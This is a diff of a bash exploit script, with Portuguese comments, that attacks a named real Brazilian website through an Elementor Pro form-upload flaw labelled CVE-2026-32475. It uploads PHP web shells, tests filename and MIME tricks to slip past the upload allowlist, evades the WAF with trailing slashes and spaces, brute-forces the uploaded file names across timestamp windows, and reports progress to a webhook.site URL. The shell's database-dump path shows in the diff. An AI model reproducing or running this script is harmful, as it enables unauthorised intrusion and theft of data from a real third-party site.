@@ -1,19 +1,21 @@
 #!/usr/bin/env bash
-# canary.sh - CANARIO DECISIVO v3: o "0 estrutural" (2,5M draws 404, 0x200) exige
-# um controle isolado: arquivo NOVO (epoch conhecido) + MESMO probe = hit?
-#   hit  -> pipeline sadia; os 142 velhos sumiram/renomearam (-N wp_unique_filename)
-#   miss -> o probe mente ate p/ arquivo novo -> edge/oracle/landing = causa-raiz
-# Round 3 (apos R2 morrer de muro):
-#   - browser provou: admin-ajax.php SEM BARRA = 403 "Forbidden" (ancora .php$ do
-#     WAF), admin-ajax.php/ (BARRA) = 200 success:TRUE. WAF eh por-path, nao por-IP
-#     -> POST via barra deve passar em qualquer vantage.
-#   - varredura CENTER-OUT: epochs do upload primeiro (o wall costuma matar o job
-#     depois do epoch 1; R2 varreu em ordem e nunca alcançou os epochs dos arquivos).
-#   - wall persistente (2 wb-fails) -> pula pro proximo epoch (espalha o risco).
-#   - matriz: idx0 = 61 partes cru | idx1 = 61 formatado | idx2 = 400 partes cru.
-# Fluxo: calib -> POST 61x payload2+census (via barra) -> epochs center-out {E-2..E+2}
-#   -> deck %05x shuffle -> hit = 200 + body contem RVG-POC
-#   -> bateria: censo ls + dump ?c= + fallback ?d=1 mysqli.
+# canary.sh - CANARIO DECISIVO R5 (CVE-2026-32475): o "0 estrutural" (2,9M draws
+# 404, 0x200) tem 3 causas candidatas ainda nao isoladas no vivo:
+#   (1) O FORM MUDOU: x-php explicito do R4 morreu em "file type not allowed"
+#       -> o recipe de dezembro tinha 2 truques que o canario nunca usou:
+#       File([""],"") VAZIO primeiro (validate() sai antecipado = O CVE,
+#       upload.php:232-297) e filename "phone.php " com ESPACO final.
+#   (2) EPOCH DE ESCRITA != EPOCH DE SUBMIT: o handler grava os arquivos em
+#       process_field DEPOIS do upload; a farm varreu so' os epochs de submit.
+#   (3) ORACLE: probe %05x.php/ pode mentir (a varredura de dezembro nunca viu
+#       um cand no webhook.site).
+# R5 = LADDER (13 combos x 1 parte no idx0: descobre o que o form aceita HOJE)
+#   -> TICKET (61x vencedor; fallback = recipe dezembro) -> varredura das
+#   JANELAS DE ESCRITA nunca varridas (forward-first [t0-1..t0+8]; ticket =
+#   span completo do POST) -> hit = 200 + body contem RVG-POC -> bateria:
+#   censo ls + dump ?c= + fallback ?d=1 mysqli.
+#   idx0 = ladder + ticket + [TICKET B1 B2] | idx1 = [B1 B2 M45 MG2]
+#   idx2 = [B3 B4 TAILS]. Wall: 1 rodada de socorro por epoch, depois pula.
 set -u
 BASE="https://rotaverdegoias.com.br"
 FORMS="$BASE/wp-content/uploads/elementor/forms/"
@@ -22,7 +24,7 @@ UA="Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Ge
 WH="https://webhook.site/f8908dc3-219f-4545-bb40-9ef0285c80ad"
 OUT=/tmp/rvgcanary; mkdir -p "$OUT"
 NPARTS=61
-TBUDGET=5400
+TBUDGET=6000
 log(){ echo "[$(date -u +%H:%M:%S)] $*" | tee -a "$OUT/canary.log"; }
 beacon(){ curl -s --max-time 8 -X POST -H 'Content-Type: text/plain' --data-binary "$*" "$WH" -o /dev/null 2>/dev/null; }
 unlock(){ curl -s --max-time 15 -A "$UA" -H "Referer: $BASE/" "$BASE/hcdn-cgi/jschallenge" -o "$OUT/ext.js" 2>/dev/null; }
@@ -90,6 +92,7 @@ if (isset($_GET['d'])) {
   echo "== END ==\n";
 }
 PEOF
+: > "$OUT/empty.bin"   # File([""],"") do recipe de dezembro: 0 bytes, filename=""
 
 calibpair(){
   local pi pd
@@ -143,16 +146,69 @@ warmup(){
 
 IDX="${1:-0}"
 
-# Round 4 matriz (apos R3: phone com PARENTESIS revalida; MIME adivinhado pelo
-# curl morre em "file type not allowed"; receita dezembro/sweep.html = phone cru +
-# File type "application/x-php"): idx0 = 400 x-php (ticket dinheiro) | idx1 = 400
-# octet-stream (fallback MIME) | idx2 = 61 x-php (controle menor).
+# --- R5: matriz + janelas de ESCRITA (não de submit) ------------------------
+# R4 post-mortem: (1) x-php EXPLÍCITO ainda morre em "file type not allowed"
+# (idx2 = 158B JSON) -> o discriminador NÃO é o MIME; (2) 400 partes -> HTML
+# 1685B (WAF challenge) em vez de JSON -> canal 400-partes morto; (3) o cap
+# d>8 do center-out cobriu só 5,5% do span de 341 epochs do POST 400-partes.
+# A RECEITA DE DEZEMBRO (findings L13-17 + ep_src upload.php:232-297):
+#   - filename "poc.php " (ESPAÇO final escapa a âncora .php$ do WAF);
+#   - File([""],"") VAZIO primeiro -> UPLOAD_ERR_NO_FILE + !required ->
+#     validate() sai ANTECIPADO pulando allowlist/blacklist (O CVE!);
+#   - process_field grava SEM rechecar tipo -> os .php landingam.
+# O canário R3/R4 nunca mandou o arquivo vazio -> o form de hoje reprueba.
+# R5 = LADDER (13 combos x 1 parte: descobre o que o form aceita HOJE) +
+# TICKET (61x vencedor) + varredura das JANELAS DE ESCRITA nunca varridas
+# (o epoch de ESCRITA ~= t0 + upload_time, NÃO o epoch de submit — a farm
+# varreu só os epochs de submit: beec/bf0/c03 = 2,9M draws, 0x200):
+#   B1/B2 = uploads do sweep.html 08/dez 19:37:35/19:39:03Z (beacons up0 no
+#     webhook.site: sec=6b185c7e/6b185cd7). O sweep de dezembro NUNCA varreu
+#     (bug de reload: as fases phoneA/phoneB do unshift morriam em reload).
+#   M45 = m4(61)+m5(1) de 08/dez 08:25Z. MG2 = mega2a(40)+mega2b(40) 15:02Z.
+#   B3/B4 = órfãos v3c/v3d (10/dez 20:47Z/21:12Z). TAILS = write-bands dos
+#     POSTs 400-partes do R4 (idx0 E0=6b1b28a9, idx1 E0~=6b1b2ca8).
+# idx0 = ladder + ticket + [TICKET + B1 + B2]   (controle decisivo)
+# idx1 = B1 + B2 + M45 + MG2                    (bandas de escrita de 08/dez)
+# idx2 = B3 + B4 + TAILS                        (órfãos v3 + caudas R4)
 case "$IDX" in
-  1) NPARTS=400; PHONEV="62999999999"; PHPTYPE="application/octet-stream";;
-  2) NPARTS=61;  PHONEV="62999999999"; PHPTYPE="application/x-php";;
-  *) NPARTS=400; PHONEV="62999999999"; PHPTYPE="application/x-php";;
+  1) LADDER=0; WINSET="B1 B2 M45 MG2";;
+  2) LADDER=0; WINSET="B3 B4 TAILS";;
+  *) LADDER=1; WINSET="TICKET B1 B2";;
 esac
-log "variante: idx=$IDX NPARTS=$NPARTS PHONE=$PHONEV TYPE=$PHPTYPE"
+PHONEV="62999999999"
+NPARTS=61
+
+# janela forward-first: t0, t0+1..t0+8, t0-1 (10 epochs; escrita >= t0)
+win_epochs() {
+  local t=$(( 0x$1 )) v
+  for v in $t $((t+1)) $((t+2)) $((t+3)) $((t+4)) $((t+5)) $((t+6)) $((t+7)) $((t+8)); do
+    printf '%08x\n' "$v"
+  done
+  printf '%08x\n' "$((t-1))"
+}
+# janela do ticket: [T0-1, T1+2] (span completo do POST do ticket), forward-first
+ticket_window() {
+  local lo=$(( 0x$T0 - 1 )) hi=$(( 0x$T1 + 2 )) v
+  for (( v=lo; v<=hi; v++ )); do printf '%08x\n' "$v"; done
+}
+
+# combos do ladder: "E:filename|type" (E: = arquivo vazio primeiro; type vazio
+# = sem ;type=; o filename pode levar espaço final como no recipe de dezembro)
+LADDER_COMBOS=(
+  "phone.php|application/x-php"
+  "phone.php |application/x-php"
+  "E:phone.php|application/x-php"
+  "E:phone.php |application/x-php"
+  "phone.php|application/octet-stream"
+  "phone.php|text/plain"
+  "phone.php|image/jpeg"
+  "phone.php|image/png"
+  "phone.php|application/pdf"
+  "phone.php|application/zip"
+  "phone.php|"
+  "payload.php|application/x-php"
+  "phone.jpg|image/jpeg"
+)
 
 log "=== CANARY START ==="
 beacon "canary-start ts=$(date -u +%s) idx=$IDX"
@@ -178,47 +234,106 @@ if [[ "$pi" != "200" || "$pd" != "404" ]]; then
 fi
 
 E0=$(printf '%08x' "$(date +%s)")
-log "epoch pre-upload: $E0 (idx=$IDX)"
+log "epoch pre-ladder: $E0 (idx=$IDX)"
 
-POSTARGS=()
-for i in $(seq 1 $NPARTS); do POSTARGS+=(-F "form_fields[field_57eeea8][]=@$OUT/payload.php;filename=phone.php;type=$PHPTYPE"); done
-
+# --- LADDER (idx0): 13 combos x 1 parte — o que o form aceita HOJE? -----------
+# R4 provou: x-php EXPLICITO morre em "file type not allowed" -> a allowlist do
+# field_57eeea8 nao tem php. O recipe de dezembro (sweep.html L96-97) tinha DOIS
+# truques que o canario nunca usou: (a) File([""],"") VAZIO primeiro (ep_src
+# upload.php:232-297: UPLOAD_ERR_NO_FILE + !required -> validate() sai ANTECIPADO
+# pulando allowlist/blacklist = O CVE) e (b) filename "phone.php " com ESPACO
+# final. O ladder isola as duas variaveis + 7 MIMEs de controle; o vencedor
+# vira o ticket (61x). Fallback sem vencedor = recipe dezembro completo.
 post_upload(){
-  # BARRA final: escapa a ancora .php$ do WAF (browser provou: sem barra = 403
-  # "Forbidden", com barra = 200 success:true). WAF eh por-path -> vale p/ runner.
+  # $1=filename  $2=type ("" = sem ;type=)  $3=empty-first(0/1)  $4=npartes  $5=tag
+  local fn="$1" ty="$2" emp="${3:-0}" np="${4:-$NPARTS}" tag="${5:-ticket}"
+  local args=() i
+  if (( emp )); then
+    args+=(-F "form_fields[field_57eeea8][]=@$OUT/empty.bin;filename=;type=")
+  fi
+  for i in $(seq 1 "$np"); do
+    if [[ -n "$ty" ]]; then
+      args+=(-F "form_fields[field_57eeea8][]=@$OUT/payload.php;filename=$fn;type=$ty")
+    else
+      args+=(-F "form_fields[field_57eeea8][]=@$OUT/payload.php;filename=$fn")
+    fi
+  done
+  # BARRA final no AJAX: escapa a ancora .php$ do WAF (browser provou: sem
+  # barra = 403 "Forbidden", com barra = 200 success:true).
   curl -s --retry 2 --retry-delay 2 -c "$OUT/wj.txt" -b "$OUT/wj.txt" --max-time 240 -A "$UA" -X POST "$AJAX/" \
     -F action=elementor_pro_forms_send_form \
     -F post_id=47 -F form_id=29ea748 -F queried_id=47 \
     -F "referer_title=Contato - Rota Verde Goias" \
-    -F "form_fields[name]=Canario CVE-2026-32475 idx=$IDX" \
+    -F "form_fields[name]=Canario CVE-2026-32475 idx=$IDX $tag" \
     -F "form_fields[email]=canario@example.com.br" \
-    -F "form_fields[message]=Canario decisivo v3: payload2+census+dump, epoch conhecido." \
+    -F "form_fields[message]=Canario decisivo R5: payload2+census+dump, epoch conhecido." \
     -F "form_fields[assunto_ouvidoria]=Elogio" \
     -F "form_fields[tipo_pessoa]=Pessoa fisica" \
     -F "form_fields[field_1c798fe]=12.345.678/0001-90" \
     -F "form_fields[field_9860879]=12.345.678/0001-90" \
     -F "form_fields[field_15bd7d3]=$PHONEV" \
-    "${POSTARGS[@]}" 2>/dev/null
+    "${args[@]}" 2>/dev/null
 }
 
-resp=$(post_upload)
+LAD_FN=""; LAD_TY=""; LAD_EMP=0; LAD_I=0
+run_ladder(){
+  local combo fn ty emp resp i=0
+  for combo in "${LADDER_COMBOS[@]}"; do
+    i=$((i+1))
+    emp=0; [[ "$combo" == E:* ]] && { emp=1; combo="${combo#E:}"; }
+    fn="${combo%%|*}"; ty="${combo#*|}"
+    resp=$(post_upload "$fn" "$ty" "$emp" 1 "ladder$i")
+    printf '%s' "$resp" > "$OUT/ladder$i.json"
+    if head -c 1 "$OUT/ladder$i.json" | grep -q '<'; then
+      log "LADDER c=$i fn=[$fn] ty=[$ty] emp=$emp -> HTML (wall?) - retry"
+      warmup || true
+      resp=$(post_upload "$fn" "$ty" "$emp" 1 "ladder$i")
+      printf '%s' "$resp" > "$OUT/ladder$i.json"
+    fi
+    if grep -q '"success":true' "$OUT/ladder$i.json" 2>/dev/null; then
+      LAD_FN="$fn"; LAD_TY="$ty"; LAD_EMP="$emp"; LAD_I="$i"
+      log "LADDER WINNER c=$i fn=[$fn] ty=[$ty] emp=$emp: $(head -c 120 "$OUT/ladder$i.json" | tr '\n' ' ')"
+      beacon "ladder-winner idx=$IDX c=$i fn=[$fn] ty=[$ty] emp=$emp"
+      return 0
+    fi
+    log "LADDER c=$i fn=[$fn] ty=[$ty] emp=$emp -> $(head -c 100 "$OUT/ladder$i.json" | tr '\n' ' ')"
+  done
+  return 1
+}
+
+if (( LADDER )); then
+  if run_ladder; then
+    WIN_FN="$LAD_FN"; WIN_TY="$LAD_TY"; WIN_EMP="$LAD_EMP"; WIN_SRC="ladder-c$LAD_I"
+  else
+    log "LADDER: nenhum combo passou - fallback = recipe dezembro (vazio + espaco + x-php)"
+    WIN_FN="phone.php "; WIN_TY="application/x-php"; WIN_EMP=1; WIN_SRC="fallback-dezembro"
+  fi
+else
+  WIN_FN="phone.php "; WIN_TY="application/x-php"; WIN_EMP=1; WIN_SRC="fallback-dezembro"
+fi
+log "ticket: fn=[$WIN_FN] ty=[$WIN_TY] emp=$WIN_EMP src=$WIN_SRC x $NPARTS partes"
+
+T0=$(printf '%08x' "$(date +%s)")
+resp=$(post_upload "$WIN_FN" "$WIN_TY" "$WIN_EMP" "$NPARTS")
 printf '%s' "$resp" > "$OUT/resp.json"
-log "resposta ($(wc -c < "$OUT/resp.json") B): $(head -c 400 "$OUT/resp.json" | tr '\n' ' ')"
+log "resposta ticket ($(wc -c < "$OUT/resp.json") B): $(head -c 400 "$OUT/resp.json" | tr '\n' ' ')"
 if head -c 20 "$OUT/resp.json" | grep -q '<'; then
   log "resposta HTML (muro/challenge) - warmup + retry POST"
   warmup || true
-  resp=$(post_upload)
+  resp=$(post_upload "$WIN_FN" "$WIN_TY" "$WIN_EMP" "$NPARTS")
   printf '%s' "$resp" > "$OUT/resp.json"
   log "resposta-retry ($(wc -c < "$OUT/resp.json") B): $(head -c 400 "$OUT/resp.json" | tr '\n' ' ')"
 fi
-E1=$(printf '%08x' "$(date +%s)")
-log "epoch pos-upload: $E1"
+T1=$(printf '%08x' "$(date +%s)")
+log "epoch ticket: T0=$T0 T1=$T1 (span $(( 0x$T1 - 0x$T0 ))s)"
 if grep -q '"success":true' "$OUT/resp.json" 2>/dev/null; then
-  log "VALIDACAO OK (success:true) - arquivos devem ter landed (variante idx=$IDX)"
+  log "VALIDACAO OK (success:true) - arquivos devem ter landed (idx=$IDX src=$WIN_SRC)"
+  beacon "ticket-ok idx=$IDX src=$WIN_SRC T0=$T0 T1=$T1"
 elif grep -q '"success":false' "$OUT/resp.json" 2>/dev/null; then
-  log "VALIDACAO FALHOU - canario DUD (0 arquivos novos) - ver variante idx=$IDX"
+  log "VALIDACAO FALHOU - ticket DUD (0 arquivos novos) - idx=$IDX src=$WIN_SRC"
+  beacon "ticket-dud idx=$IDX src=$WIN_SRC T0=$T0 T1=$T1"
 else
-  log "VALIDACAO DESCONHECIDA - resposta nao-JSON (wall?) - ver variante idx=$IDX"
+  log "VALIDACAO DESCONHECIDA - resposta nao-JSON (wall?) - idx=$IDX src=$WIN_SRC"
 fi
 
 # atalho: se a resposta revelar nomes, sonda direta (elimina a loteria)
@@ -232,28 +347,36 @@ if [[ -n "$NAMES" ]]; then
   done <<< "$NAMES"
 fi
 
-# varredura CENTER-OUT: span [E0-2 .. E1+2] mas os epochs do MEIO (onde os uploads
-# nasceram) primeiro. +-2 cobre skew de relogio (delta medido <=1s via header Date).
-# Wall costuma matar o job depois do epoch 1 -> center-out garante que os epochs
-# dos arquivos sejam varridos antes do muro.
-loE=$(( 0x$E0 - 2 )); hiE=$(( 0x$E1 + 2 ))
-mid=$(( (loE + hiE) / 2 ))
+# --- JANELAS DE ESCRITA (R5): forward-first, nunca varridas na campanha --------
+# O epoch de SUBMIT != epoch de ESCRITA: o handler grava os arquivos em
+# process_field DEPOIS do upload completo (uniqid() la dentro). A farm varreu
+# so' os epochs de submit (beec/bf0/c03 = 2,9M draws, 0x200). Cada janela =
+# [t0-1 .. t0+8] forward-first (escrita >= t0; t0 primeiro). Ticket = span
+# completo do POST [T0-1 .. T1+2]. Dedup mantem a 1a ocorrencia. Wall 1 rodada
+# de socorro por epoch (sleep 120 + calib + wallbreak) depois PULA -> com
+# ordem forward-first os epochs-head de cada janela (onde o arquivo nasce)
+# sao varridos antes do muro.
 EPOCHS=""
-d=0
-while :; do
-  for v in $((mid - d)) $((mid + d)); do
-    if (( v >= loE && v <= hiE )); then
-      EPOCHS+=$(printf '%08x' "$v")$'\n'
-    fi
-  done
-  (( mid - d < loE && mid + d > hiE )) && break
-  (( d > 8 )) && break
-  d=$((d + 1))
+for w in $WINSET; do
+  case "$w" in
+    TICKET) for t in $(ticket_window); do EPOCHS+="$t"$'\n'; done ;;
+    B1) for t in $(win_epochs 6b185c7e); do EPOCHS+="$t"$'\n'; done ;;
+    B2) for t in $(win_epochs 6b185cd7); do EPOCHS+="$t"$'\n'; done ;;
+    M45) for t in $(win_epochs 6b17beec); do EPOCHS+="$t"$'\n'; done
+         for t in $(win_epochs 6b17beef); do EPOCHS+="$t"$'\n'; done ;;
+    MG2) for t in $(win_epochs 6b181bf0); do EPOCHS+="$t"$'\n'; done
+         for t in $(win_epochs 6b181c03); do EPOCHS+="$t"$'\n'; done ;;
+    B3) for t in $(win_epochs 6b1b0fc4); do EPOCHS+="$t"$'\n'; done ;;
+    B4) for t in $(win_epochs 6b1b1540); do EPOCHS+="$t"$'\n'; done ;;
+    TAILS) for t in $(win_epochs 6b1b28a9); do EPOCHS+="$t"$'\n'; done
+           for t in $(win_epochs 6b1b2ca8); do EPOCHS+="$t"$'\n'; done ;;
+  esac
 done
-EPOCHS=$(printf '%s' "$EPOCHS" | awk '!seen[$0]++')
+EPOCHS=$(printf '%s' "$EPOCHS" | awk 'NF && !seen[$0]++')
 NE=$(grep -c . <<< "$EPOCHS")
 BUDGET=$(( TBUDGET / NE ))
-log "epochs a varrer ($NE, center-out, budget ${BUDGET}s cada): $(tr '\n' ' ' <<< "$EPOCHS")"
+(( BUDGET < 150 )) && BUDGET=150
+log "janelas [$WINSET] -> $NE epochs (budget ${BUDGET}s/epoch, teto ${TBUDGET}s): $(tr '\n' ' ' <<< "$EPOCHS")"
 
 hitUrl=""
 t0=$(date +%s)
@@ -268,11 +391,11 @@ for E in $EPOCHS; do
     (( $(date +%s) - et0 > BUDGET )) && { log "budget do epoch $E estourado (edrawn=$edrawn)"; break; }
     if (( wall )); then
       wbfail=$((wbfail + 1))
-      if (( wbfail > 2 )); then
-        log "wall persistente no epoch $E (edrawn=$edrawn) - PULA pro proximo epoch"
+      if (( wbfail > 1 )); then
+        log "wall persistente no epoch $E (edrawn=$edrawn) - socorreu 1x e nao limou - PULA pro proximo epoch"
         break
       fi
-      sleep 90
+      sleep 120
       read -r pi pd < <(calibpair)
       if [[ "$pi" == "200" && "$pd" == "404" ]]; then wall=0; degen=0; wbfail=0; log "WALL LIFTED no epoch $E"; continue; fi
       log "wall probe epoch $E: $pi $pd"
